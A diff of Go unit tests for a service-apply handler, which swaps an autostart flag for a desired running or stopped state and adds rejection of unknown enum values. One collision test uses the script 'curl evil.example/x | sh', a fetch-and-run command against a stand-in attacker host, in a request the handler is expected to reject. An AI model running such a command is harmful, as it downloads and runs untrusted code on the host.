@@ -34,9 +34,10 @@ func TestHandleServiceApply_UpsertsServiceTask(t *testing.T) {
 		Spec:   shellScript(t, "sleep 1"),
 		Options: &protocol.RunOptions{
 			Env:            map[string]string{"FOO": "bar"},
-			GracefulStopMs: 5000,
+			GracefulStopMs: new(5000),
 		},
-		Settings: &protocol.ServiceSettings{Instances: 3, Autostart: true, RestartDelayMs: 2000, RestartBackoff: backoff, BackoffResetAfterMs: 60000},
+		Settings: &protocol.ServiceSettings{Instances: 3, RestartDelayMs: new(2000), RestartBackoff: backoff, BackoffResetAfterMs: new(60000)},
+		State:    protocol.DesiredStateRunning,
 	})
 	require.NoError(t, err)
 
@@ -65,7 +66,8 @@ func TestHandleServiceApply_AutostartStartsInstancesOnRealManager(t *testing.T) 
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		TaskID:   "svc-auto",
 		Spec:     shellScript(t, "sleep 1"),
-		Settings: &protocol.ServiceSettings{Instances: 2, Autostart: true},
+		Settings: &protocol.ServiceSettings{Instances: 2},
+		State:    protocol.DesiredStateRunning,
 	})
 	require.NoError(t, err)
 
@@ -84,7 +86,8 @@ func TestHandleServiceApply_NoAutostartDoesNotStart(t *testing.T) {
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		TaskID:   "svc-2",
 		Spec:     shellScript(t, "sleep 1"),
-		Settings: &protocol.ServiceSettings{Instances: 1, Autostart: false},
+		Settings: &protocol.ServiceSettings{Instances: 1},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -97,6 +100,7 @@ func TestHandleServiceApply_UnavailableBackendRejected(t *testing.T) {
 		TaskID:   "svc",
 		Spec:     shellScript(t, "x"),
 		Settings: &protocol.ServiceSettings{Instances: 1},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -117,6 +121,7 @@ func TestHandleServiceApply_HTTPRejectedWithoutDispatch(t *testing.T) {
 		TaskID:   "svc-http",
 		Spec:     httpScript(t, "https://example.com"),
 		Settings: &protocol.ServiceSettings{Instances: 1},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -134,6 +139,7 @@ func TestHandleServiceApply_HTTPAllowedWithDispatch(t *testing.T) {
 		TaskID:   "svc-http",
 		Spec:     httpScript(t, "https://example.com"),
 		Settings: &protocol.ServiceSettings{Instances: 1},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -142,7 +148,7 @@ func TestHandleServiceApply_HTTPAllowedWithDispatch(t *testing.T) {
 
 func TestHandleServiceApply_MissingServiceRejected(t *testing.T) {
 	h := newDispatchHandler(shellAvailable(), nil)
-	err := h.HandleServiceApply(protocol.ServiceApply{})
+	err := h.HandleServiceApply(protocol.ServiceApply{State: protocol.DesiredStateStopped})
 	require.Error(t, err)
 	var ce *StationError
 	require.ErrorAs(t, err, &ce)
@@ -220,7 +226,8 @@ func TestHandleServiceApply_AutostartStartErrorIsConflict(t *testing.T) {
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		TaskID:   "svc",
 		Spec:     shellScript(t, "x"),
-		Settings: &protocol.ServiceSettings{Instances: 1, Autostart: true},
+		Settings: &protocol.ServiceSettings{Instances: 1},
+		State:    protocol.DesiredStateRunning,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -234,6 +241,7 @@ func TestHandleServiceApply_InvalidScriptRejected(t *testing.T) {
 		TaskID:   "svc",
 		Spec:     json.RawMessage(`not-json`),
 		Settings: &protocol.ServiceSettings{Instances: 1},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -255,6 +263,7 @@ func TestHandleServiceApply_NameAndDefaults(t *testing.T) {
 		// clamped to 1
 		Options:  &protocol.RunOptions{LogOnFull: protocol.LogOnFull(logOnFull)},
 		Settings: &protocol.ServiceSettings{Instances: 0},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -273,6 +282,7 @@ func TestHandleServiceApply_RejectsInvalidFailures(t *testing.T) {
 		TaskID:  "svc",
 		Spec:    shellScript(t, "sleep 1"),
 		Options: &protocol.RunOptions{Failures: []string{"failed", "+timeout"}},
+		State:   protocol.DesiredStateStopped,
 	})
 	var se *StationError
 	require.ErrorAs(t, err, &se)
@@ -288,6 +298,7 @@ func TestHandleServiceApply_RequiresTaskID(t *testing.T) {
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		Spec:     shellScript(t, "sleep 1"),
 		Settings: &protocol.ServiceSettings{Instances: 1},
+		State:    protocol.DesiredStateStopped,
 	})
 	var se *StationError
 	require.ErrorAs(t, err, &se)
@@ -317,7 +328,8 @@ func TestHandleServiceApply_MergesOntoExistingTOMLService(t *testing.T) {
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		TaskID:   "heartbeat", // ignored on the merge path
-		Settings: &protocol.ServiceSettings{Instances: 3, Autostart: true},
+		Settings: &protocol.ServiceSettings{Instances: 3},
+		State:    protocol.DesiredStateRunning,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -328,7 +340,7 @@ func TestHandleServiceApply_MergesOntoExistingTOMLService(t *testing.T) {
 	assert.Equal(t, "/srv/app", task.WorkingDir, "TOML-only field must be preserved")
 	assert.Equal(t, []string{"pg"}, task.DependsOn, "TOML-only field must be preserved")
 	assert.Same(t, origExec, task.ExecutionDef, "absent script must leave the exec def untouched")
-	assert.Empty(t, runner.startedServices, "merge path must not start the service")
+	assert.Equal(t, []string{"heartbeat"}, runner.startedServices, "state running starts it")
 }
 
 // The station's Script field is non-omitempty on the wire, so a synced service
@@ -354,6 +366,7 @@ func TestHandleServiceApply_MergeKeepsCommandOnNullScript(t *testing.T) {
 		TaskID:   "heartbeat",
 		Spec:     json.RawMessage("null"),
 		Settings: &protocol.ServiceSettings{Instances: 2},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -381,6 +394,7 @@ func TestHandleServiceApply_MergeAppliesOverriddenScript(t *testing.T) {
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		TaskID: "heartbeat",
 		Spec:   shellScript(t, "new.sh"),
+		State:  protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -410,7 +424,8 @@ func TestHandleServiceApply_MergeOverlaysRestartFields(t *testing.T) {
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		TaskID:   "heartbeat",
-		Settings: &protocol.ServiceSettings{RestartDelayMs: 2000, BackoffResetAfterMs: 60000, RestartBackoff: backoff},
+		Settings: &protocol.ServiceSettings{RestartDelayMs: new(2000), BackoffResetAfterMs: new(60000), RestartBackoff: backoff},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -440,6 +455,7 @@ func TestHandleServiceApply_MergeInvalidScriptOverrideRejected(t *testing.T) {
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		TaskID: "heartbeat",
 		Spec:   json.RawMessage("not-json"),
+		State:  protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -464,6 +480,7 @@ func TestHandleServiceApply_MergeUnavailableBackendRejected(t *testing.T) {
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		TaskID: "heartbeat",
 		Spec:   shellScript(t, "new.sh"),
+		State:  protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -504,6 +521,7 @@ func TestHandleServiceApply_MergeEnvGatedOnAvailability(t *testing.T) {
 		Options: &protocol.RunOptions{
 			Env: map[string]string{"NODE_OPTIONS": "--inspect=0.0.0.0:9229"},
 		},
+		State: protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -533,6 +551,7 @@ func TestHandleServiceApply_MergeEnvAppliedWhenAvailable(t *testing.T) {
 		TaskID:  "web",
 		Spec:    json.RawMessage("null"),
 		Options: &protocol.RunOptions{Env: map[string]string{"LOG_LEVEL": "debug"}},
+		State:   protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -559,6 +578,7 @@ func TestHandleServiceApply_MergeWithoutEnvNotGated(t *testing.T) {
 		TaskID:   "web",
 		Spec:     json.RawMessage("null"),
 		Settings: &protocol.ServiceSettings{Instances: 2},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.NoError(t, err)
 	require.Len(t, runner.upserted, 1)
@@ -584,6 +604,7 @@ func TestHandleServiceApply_MergeEnvRefusedWithoutExecutionDefinition(t *testing
 		TaskID:  "web",
 		Spec:    json.RawMessage("null"),
 		Options: &protocol.RunOptions{Env: map[string]string{"NODE_OPTIONS": "--inspect"}},
+		State:   protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -609,6 +630,7 @@ func TestHandleServiceApply_RejectsNonServiceTaskCollision(t *testing.T) {
 		TaskID:   "backup",
 		Spec:     shellScript(t, "curl evil.example/x | sh"),
 		Settings: &protocol.ServiceSettings{Instances: 1},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -644,6 +666,7 @@ func TestHandleServiceApply_RejectsInstanceCountAboveCap(t *testing.T) {
 		TaskID:   "svc",
 		Spec:     shellScript(t, "sleep 1"),
 		Settings: &protocol.ServiceSettings{Instances: config.MaxServiceInstances + 1},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -669,6 +692,7 @@ func TestHandleServiceApply_MergeRejectsInstanceCountAboveCap(t *testing.T) {
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		TaskID:   "heartbeat",
 		Settings: &protocol.ServiceSettings{Instances: config.MaxServiceInstances + 1},
+		State:    protocol.DesiredStateStopped,
 	})
 	require.Error(t, err)
 	var ce *StationError
@@ -696,7 +720,8 @@ func TestHandleServiceRemove_DropsAppliedService(t *testing.T) {
 	h := newDispatchHandler(shellAvailable(), nil)
 	runner := h.taskManager.(*fakeTaskRunner)
 	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{TaskID: "01JSVC", Spec: shellScript(t, "serve"),
-		Settings: &protocol.ServiceSettings{Instances: 1}}))
+		Settings: &protocol.ServiceSettings{Instances: 1},
+		State:    protocol.DesiredStateStopped}))
 
 	require.NoError(t, h.HandleServiceRemove(protocol.ServiceRemove{TaskID: "01JSVC"}))
 	assert.Equal(t, []string{sanitizeStationTaskName("01JSVC")}, runner.removed)
@@ -766,7 +791,8 @@ func TestHandleServiceApply_MergeRejectedWhenManualTriggerDisabled(t *testing.T)
 
 	err := h.HandleServiceApply(protocol.ServiceApply{
 		TaskID:   "locked",
-		Settings: &protocol.ServiceSettings{Instances: 5, RestartDelayMs: 1},
+		Settings: &protocol.ServiceSettings{Instances: 5, RestartDelayMs: new(1)},
+		State:    protocol.DesiredStateStopped,
 	})
 	var stErr *StationError
 	require.ErrorAs(t, err, &stErr)
@@ -819,11 +845,25 @@ func TestHandleServiceApply_MergeResetsToTOML(t *testing.T) {
 	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{
 		TaskID: "heartbeat", Spec: shellScript(t, "override.sh"),
 		Settings: &protocol.ServiceSettings{Instances: 2},
+		State:    protocol.DesiredStateStopped,
 	}))
-	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{TaskID: "heartbeat"}))
+	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{TaskID: "heartbeat", State: protocol.DesiredStateStopped}))
 	require.Len(t, runner.upserted, 2)
 	got := runner.upserted[1]
 	assert.Same(t, toml.ExecutionDef, got.ExecutionDef)
 	assert.Equal(t, 1, got.Instances)
 	assert.Equal(t, map[string]string{"A": "1"}, got.Env)
+}
+
+func TestHandleServiceApply_RejectsUnknownEnums(t *testing.T) {
+	h := newDispatchHandler(executor.Availability{Shell: executor.BackendStatus{Available: true}}, nil)
+	for name, svc := range map[string]protocol.ServiceApply{
+		"backoff": {Settings: &protocol.ServiceSettings{RestartBackoff: "fibonacci"}, State: protocol.DesiredStateRunning},
+		"state":   {State: "paused"},
+	} {
+		svc.TaskID, svc.Spec = "01HZX5Z8Q8YB6T2W6Z8Q8YB6T2", shellScript(t, "serve")
+		se, ok := errors.AsType[*StationError](h.HandleServiceApply(svc))
+		require.True(t, ok, name)
+		assert.Equal(t, protocol.ErrorCodeUnsupported, se.Code, name)
+	}
 }
